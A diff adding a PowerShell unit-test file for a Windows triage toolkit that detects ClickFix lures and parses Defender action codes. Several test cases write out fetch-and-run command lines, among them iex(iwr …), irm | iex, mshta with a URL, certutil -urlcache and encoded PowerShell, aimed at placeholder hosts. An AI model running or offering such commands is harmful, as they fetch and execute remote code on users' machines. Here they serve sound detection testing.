@@ -1,0 +1,55 @@
+<#
+    TATAR Triage Toolkit - ClickFix and Defender action unit tests (Windows only).
+
+    Test-RunDialogDownloadRun says whether a command typed into Win+R downloads
+    and runs code (a ClickFix lure); Get-DefenderActionName reads a Defender
+    1117 action from its name, or from its number when the name arrives as an
+    unresolved %%NNN reference. Both came from one machine in ordinary use.
+
+    Run from the repo root: powershell -NoProfile -File tests\Test-ClickFix.ps1
+    Exit code: 0 = all cases passed, 1 = at least one failed.
+#>
+#Requires -Version 5.1
+param([string]$Collector = (Join-Path $PSScriptRoot '..\Tatar.ps1'))
+$ErrorActionPreference = 'Stop'
+$pass = 0; $fail = 0
+$src = [IO.File]::ReadAllText($Collector)
+foreach ($fn in @('Test-RunDialogDownloadRun','Get-DefenderActionName')) {
+    $st = $src.IndexOf("function $fn")
+    if ($st -lt 0) { Write-Host "FAIL  $fn not found" -ForegroundColor Red; exit 1 }
+    $d = 0; $i = $src.IndexOf('{', $st)
+    while ($i -lt $src.Length) { if ($src[$i] -eq '{') { $d++ } elseif ($src[$i] -eq '}') { $d--; if ($d -eq 0) { break } }; $i++ }
+    Invoke-Expression $src.Substring($st, $i - $st + 1)
+}
+Write-Host ("Lifted {0} from {1}" -f (@('Test-RunDialogDownloadRun','Get-DefenderActionName') -join ', '), (Split-Path $Collector -Leaf)); Write-Host ''
+function Check { param([string]$L, $Got, $Want)
+    if ("$Got" -eq "$Want") { $script:pass++; Write-Host "  PASS  $L" -ForegroundColor Green }
+    else { $script:fail++; Write-Host "  FAIL  $L  expected [$Want], got [$Got]" -ForegroundColor Red } }
+
+# ---- Run dialog: download and run (High) --------------------------------
+Check 'iex(iwr ...) as seen on a real machine'   (Test-RunDialogDownloadRun 'powershell iex(iwr cloudcheckic.example/check -UseBasicParsing)') $true
+Check 'irm | iex'                                 (Test-RunDialogDownloadRun 'powershell -w h -c "irm https://x.example/a | iex"') $true
+Check 'Invoke-Expression + DownloadString'        (Test-RunDialogDownloadRun 'powershell Invoke-Expression (New-Object Net.WebClient).DownloadString(''http://x/a'')') $true
+Check 'mshta with a URL'                          (Test-RunDialogDownloadRun 'mshta https://x.example/verify.hta') $true
+Check 'WebDAV over SSL, then rundll32'            (Test-RunDialogDownloadRun 'cmd /c pushd \\abc.example.xyz@SSL\0b3f & rundll32 pf.ch,#1') $true
+Check 'certutil -urlcache'                        (Test-RunDialogDownloadRun 'certutil -urlcache -split -f http://x/a.exe a.exe') $true
+Check 'encoded PowerShell'                        (Test-RunDialogDownloadRun 'powershell -enc SQBFAFgAIAAoAGkAdwByACAAeAApAA==') $true
+# ---- Run dialog: ordinary administration (stays Review) -----------------
+Check 'powershell alone'                          (Test-RunDialogDownloadRun 'powershell') $false
+Check 'cmd'                                       (Test-RunDialogDownloadRun 'cmd') $false
+Check 'a UNC share'                               (Test-RunDialogDownloadRun '\\fileserver\share') $false
+Check 'iwr without iex (download only)'           (Test-RunDialogDownloadRun 'powershell iwr https://x/a -OutFile a.zip') $false
+Check 'a URL in the Run dialog'                   (Test-RunDialogDownloadRun 'https://example.com') $false
+Check 'empty'                                     (Test-RunDialogDownloadRun '') $false
+# ---- Defender action ------------------------------------------------------
+Check 'a resolved name is kept'                   (Get-DefenderActionName 'Quarantine' '2') 'Quarantine'
+Check '%%809 is read from the Action ID'          (Get-DefenderActionName '%%809' '6') 'Allow'
+Check 'Remove by ID'                              (Get-DefenderActionName '' '3') 'Remove'
+Check 'Block by ID'                               (Get-DefenderActionName '%%887' '10') 'Block'
+Check 'No action by ID'                           (Get-DefenderActionName '%%809' '9') 'No action'
+Check 'unresolved with an unknown ID'             (Get-DefenderActionName '%%809' '77') 'unresolved (%%809)'
+Check 'nothing at all'                            (Get-DefenderActionName '' '') ''
+
+Write-Host ''
+Write-Host ("clickfix and defender action: {0} passed, {1} failed" -f $pass, $fail)
+if ($fail -gt 0) { exit 1 }; exit 0
